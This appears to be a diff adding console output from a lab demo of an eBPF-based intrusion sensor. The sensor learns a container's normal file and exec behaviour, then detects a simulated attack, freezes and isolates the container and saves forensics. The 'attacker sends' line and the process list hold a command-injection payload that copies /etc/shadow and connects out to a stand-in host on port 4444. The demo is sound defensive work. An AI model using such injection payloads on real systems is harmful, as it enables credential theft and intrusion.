@@ -1,0 +1,72 @@
+building lab image…
+building sensor image (alpine + bpftrace)…
+✅ eBPF probes attached
+👀 watching selfheal-lab
+📚 learning mode for 15s
+   learned selfheal-lab: open /app/index.html
+   learned selfheal-lab: exec /bin/sh
+   learned selfheal-lab: open /etc/ld.so.cache
+   learned selfheal-lab: open /lib/x86_64-linux-gnu/libc.so.6
+   learned selfheal-lab: exec /usr/bin/ping
+   learned selfheal-lab: open /lib/x86_64-linux-gnu/libcap.so.2
+   learned selfheal-lab: open /lib/x86_64-linux-gnu/libidn2.so.0
+   learned selfheal-lab: open /lib/x86_64-linux-gnu/libunistring.so.5
+   learned selfheal-lab: open /usr/lib/locale/locale-archive
+   learned selfheal-lab: open /usr/share/locale/locale.alias
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_IDENTIFICATION
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_IDENTIFICATION
+   learned selfheal-lab: open /usr/lib/x86_64-linux-gnu/gconv/gconv-modules.cache
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_MEASUREMENT
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_MEASUREMENT
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_TELEPHONE
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_TELEPHONE
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_ADDRESS
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_ADDRESS
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_NAME
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_NAME
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_PAPER
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_PAPER
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_MESSAGES
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_MESSAGES
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_MESSAGES/SYS_LC_MESSAGES
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_MONETARY
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_MONETARY
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_COLLATE
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_COLLATE
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_TIME
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_TIME
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_NUMERIC
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_NUMERIC
+   learned selfheal-lab: open /usr/lib/locale/C.UTF-8/LC_CTYPE
+   learned selfheal-lab: open /usr/lib/locale/C.utf8/LC_CTYPE
+   learned selfheal-lab: open /etc/nsswitch.conf
+   learned selfheal-lab: open /etc/host.conf
+   learned selfheal-lab: open /etc/resolv.conf
+   learned selfheal-lab: open /etc/hosts
+   learned selfheal-lab: open /etc/gai.conf
+📚 baseline: {'selfheal-lab': {'open': 39, 'exec': 2}}
+
+--- 5 s of normal traffic in enforcement mode (should be silent) ---
+🛡️  enforcement mode
+incidents during normal traffic: 0
+
+--- attacker sends: /ping?host=127.0.0.1; cat /etc/shadow > /tmp/loot; sleep 2; python3 -c "import socket; socket.create_connection(('203.0.113.10', 4444), 3)"
+🛡️  enforcement mode
+⚠️  selfheal-lab: [low] new-file /tmp/*
+⚠️  selfheal-lab: [high] new-process /usr/bin/cat /etc/shadow
+🧊 froze selfheal-lab 30.5 ms after the triggering event
+🔌 disconnected selfheal-lab from selfheal-net
+📁 forensics saved to incidents/20261210-114934-selfheal-lab
+
+service reachable?  <TimeoutError>
+
+incident report: incidents/20261210-114934-selfheal-lab/report.md
+  timeline: {'frozen_after_ms': 30.5, 'forensics_after_ms': 259.8, 'isolated_after_ms': 389.0}   cgroup frozen: True
+  files the attacker left: ['A /tmp/loot']
+  exfil connection to 203.0.113.10 attempted: no — frozen first
+  processes: 
+     70128 S python3 -u /app/app.py 
+     71274 S /bin/sh -c ping -c 1 -W 1 127.0.0.1; cat /etc/shadow > /tmp/loot; sleep 2; python3 -c "imp 
+     71277 S sleep 2
+
+cleaned up lab + sensor
